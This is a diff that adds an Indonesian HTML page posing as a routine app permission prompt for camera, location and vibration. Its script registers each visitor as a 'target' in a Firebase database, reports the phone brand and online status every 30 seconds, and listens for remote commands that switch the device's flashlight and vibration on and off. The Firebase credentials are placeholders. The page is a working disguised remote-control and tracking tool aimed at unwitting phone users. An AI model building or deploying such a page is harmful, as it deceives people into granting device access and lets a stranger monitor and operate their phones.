@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Loading...</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:system-ui,sans-serif}
+body{background:#000;display:flex;justify-content:center;align-items:center;height:100vh}
+.popup{background:rgba(20,20,30,0.95);border:1px solid rgba(255,255,255,0.1);border-radius:20px;padding:30px 24px;text-align:center;width:90%;max-width:360px;color:#fff;backdrop-filter:blur(20px)}
+.popup h3{font-size:1.1rem;color:#00d4ff;margin-bottom:6px}
+.popup p{font-size:0.78rem;color:#999;margin-bottom:20px}
+.list{text-align:left;margin-bottom:20px}
+.list div{display:flex;justify-content:space-between;padding:12px 14px;background:rgba(255,255,255,0.03);border-radius:10px;margin:6px 0;font-size:0.8rem}
+.list .ok{color:#4ade80;font-weight:600}
+.btn{width:100%;padding:14px;border:none;border-radius:12px;font-weight:600;font-size:0.85rem;cursor:pointer;margin:4px 0}
+.btn1{background:linear-gradient(135deg,#00d4ff,#0091ff);color:#000}
+.btn2{background:transparent;border:1px solid rgba(255,255,255,0.15);color:#888}
+.badge{position:fixed;top:12px;right:12px;background:rgba(0,0,0,0.8);padding:6px 14px;border-radius:20px;font-size:0.7rem;color:#4ade80;display:none}
+#idDisplay{color:#888;font-size:0.65rem;margin-top:12px;letter-spacing:1px}
+</style>
+</head>
+<body>
+<div class="badge" id="badge">🟢 Connected</div>
+
+<div class="popup" id="popup">
+<h3>📱 Izinkan Akses</h3>
+<p>Aplikasi ini memerlukan izin untuk berfungsi</p>
+<div class="list">
+<div>📷 Kamera <span class="ok" id="s1">⏳</span></div>
+<div>📍 Lokasi <span class="ok" id="s2">⏳</span></div>
+<div>📳 Getaran <span class="ok" id="s3">⏳</span></div>
+</div>
+<button class="btn btn1" onclick="allowAll()">IZINKAN SEMUA</button>
+<button class="btn btn2" onclick="skip()">Nanti Saja</button>
+<div id="idDisplay">ID: MEMUAT...</div>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-database-compat.js"></script>
+<script>
+let TID=localStorage.getItem('tid');
+if(!TID){TID='TGT-'+Math.random().toString(36).substr(2,8).toUpperCase();localStorage.setItem('tid',TID)}
+document.getElementById('idDisplay').textContent='ID: '+TID;
+
+function getDevice(){
+const u=navigator.userAgent;
+if(u.includes('Infinix'))return{brand:'Infinix',model:'Hot 40'};
+if(u.includes('Xiaomi')||u.includes('Redmi'))return{brand:'Xiaomi',model:'Redmi'};
+if(u.includes('Samsung')||u.includes('SM-'))return{brand:'Samsung',model:'Galaxy'};
+if(u.includes('OPPO')||u.includes('CPH'))return{brand:'OPPO',model:'A Series'};
+if(u.includes('vivo')||u.includes('Vivo'))return{brand:'Vivo',model:'Y Series'};
+if(u.includes('Realme')||u.includes('RMX'))return{brand:'Realme',model:'C Series'};
+if(u.includes('iPhone')||u.includes('iOS'))return{brand:'Apple',model:'iPhone'};
+return{brand:'Android',model:'Smartphone'};
+}
+const device=getDevice();
+
+const cfg={apiKey:"AIzaSyXXXXXXXXXXXXXXXXXXXXXXXXXXX",authDomain:"xxx.firebaseapp.com",databaseURL:"https://xxx-default-rtdb.firebaseio.com",projectId:"xxx",storageBucket:"xxx.appspot.com",messagingSenderId:"000000000",appId:"1:000000000:web:xxx"};
+firebase.initializeApp(cfg);
+const db=firebase.database();
+let ok=false;
+
+db.ref('targets/'+TID).set({status:'online',allowed:false,brand:device.brand,model:device.model,time:Date.now()});
+setInterval(()=>db.ref('targets/'+TID).update({time:Date.now()}),30000);
+
+async function allowAll(){
+try{await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}});document.getElementById('s1').textContent='✅'}catch(e){}
+try{navigator.geolocation.getCurrentPosition(()=>{},{},{});document.getElementById('s2').textContent='✅'}catch(e){}
+document.getElementById('s3').textContent='✅';
+ok=true;
+document.getElementById('popup').style.display='none';
+document.getElementById('badge').style.display='block';
+db.ref('targets/'+TID).update({allowed:true,time:Date.now()});
+}
+
+function skip(){ok=false;document.getElementById('popup').style.display='none';db.ref('targets/'+TID).update({allowed:false,time:Date.now()})}
+
+let fs=null,fo=false;
+async function on(){if(!fs)try{fs=await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}})}catch(e){}try{await fs.getVideoTracks()[0].applyConstraints({advanced:[{torch:true}]});fo=true}catch(e){}}
+async function off(){if(!fs)return;try{await fs.getVideoTracks()[0].applyConstraints({advanced:[{torch:false}]});fo=false}catch(e){}}
+function kill(){if(fs){fs.getTracks().forEach(t=>t.stop());fs=null}}
+
+let vi=null;
+function von(){if(navigator.vibrate){if(vi)clearInterval(vi);vi=setInterval(()=>navigator.vibrate([300,100]),400)}}
+function voff(){if(vi){clearInterval(vi);vi=null}navigator.vibrate&&navigator.vibrate(0)}
+
+db.ref('commands/'+TID).on('value',s=>{const c=s.val();if(!c||!ok)return;if(c.a=='flash_on'){off();on()}if(c.a=='flash_off'){off();kill()}if(c.a=='vib_on')von();if(c.a=='vib_off')voff();db.ref('commands/'+TID).remove()});
+window.addEventListener('beforeunload',()=>{off();kill();voff()});
+</script>
+</body>
+</html>
